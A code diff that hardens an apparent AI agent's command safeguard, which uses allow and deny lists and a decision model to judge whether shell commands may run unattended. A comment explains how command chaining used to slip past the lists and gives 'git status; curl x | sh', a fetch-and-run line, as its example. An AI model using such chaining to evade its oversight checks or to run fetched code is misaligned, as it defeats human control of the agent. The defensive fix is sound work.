@@ -390,6 +390,69 @@ def matches(path: str, globs: list[str]) -> bool:
 
 # ── command adjudicator ──────────────────────────────────────────────────────
 
+# fnmatch's `*` matches `;`, `&&`, `|` and newlines, so `git status; curl x | sh` used to
+# match `git status*` and be allowed without the model, and `ls && git push` slipped past
+# `git push*`, which only anchors at the start. Lists are therefore checked per sub-command.
+# The split ignores quoting on purpose: a separator inside quotes over-splits, which can only
+# send a command to the model or deny it, never allow more.
+_SHELL_SPLIT = re.compile(r"\|\||&&|[;&|\n\r`]|\$\(|<\(|>\(|\)")
+# A fd duplication such as `2>&1` is not a separator or a file write.
+_FD_DUP = re.compile(r"\d*[<>]&\d+")
+# Code that runs or writes in a way the allow list cannot see: command or process
+# substitution, a redirection to a file. Such a command is never fast-path allowed.
+_ALLOW_OPAQUE = re.compile(r"`|\$\(|<\(|>\(|>")
+_LEAD_ASSIGN = re.compile(r"^(?:[A-Za-z_][A-Za-z0-9_]*=\S*\s+)+")
+# Prefixes that run the rest of the line as a command: stripped before the deny check only.
+_WRAPPERS = ("rtk", "sudo", "command", "exec", "nohup", "time", "nice", "builtin", "xargs")
+
+
+def shell_segments(command: str) -> list[str]:
+    """The sub-commands of `command`, split on shell separators and substitutions."""
+    text = _FD_DUP.sub(" ", command)
+    return [s for s in (seg.strip() for seg in _SHELL_SPLIT.split(text)) if s]
+
+
+def _deny_forms(segment: str) -> list[str]:
+    """`segment` as written plus with subshell openers, `VAR=x` and wrapper prefixes peeled.
+
+    `FOO=1 git push`, `(git push)` and `sudo git push` must hit `git push*` too.
+    """
+    forms = [segment]
+    s = segment
+    while True:
+        prev = s
+        s = s.lstrip("({!").strip()
+        s = _LEAD_ASSIGN.sub("", s)
+        head, _, rest = s.partition(" ")
+        if head in _WRAPPERS:
+            s = rest.strip()
+        if s == prev:
+            break
+        if s:
+            forms.append(s)
+    return forms
+
+
+def command_denied(command: str, deny: list[str]) -> bool:
+    """True when the whole command or any sub-command matches the deny list."""
+    if matches(command, deny):
+        return True
+    return any(matches(f, deny) for seg in shell_segments(command) for f in _deny_forms(seg))
+
+
+def command_allowed(command: str, allow: list[str]) -> bool:
+    """True only when every sub-command matches the allow list as written.
+
+    No wrapper or `VAR=x` is peeled here (`sudo ls`, `GIT_EXTERNAL_DIFF=x git diff` run more
+    than the listed command), and a substitution or file redirection is never fast-path
+    allowed: the model sees those.
+    """
+    if _ALLOW_OPAQUE.search(_FD_DUP.sub(" ", command)):
+        return False
+    segments = shell_segments(command)
+    return bool(segments) and all(matches(s, allow) for s in segments)
+
+
 def decide_command(command: str, adj: dict, home: str = "", allow: list[str] | None = None,
                    deny: list[str] | None = None) -> dict:
     """Ask the decision model whether `command` is safe to run unattended.
@@ -406,9 +469,9 @@ def decide_command(command: str, adj: dict, home: str = "", allow: list[str] | N
         return {"decision": "deny", "confidence": 0.0, "reason": reason}
 
     # Deny first: a pattern on both lists must never be allowed.
-    if deny and matches(command, deny):
+    if deny and command_denied(command, deny):
         return closed("on the deny list")
-    if allow and matches(command, allow):
+    if allow and command_allowed(command, allow):
         return {"decision": "allow", "confidence": 1.0, "reason": "on the allow list"}
 
     if not adj.get("enabled"):
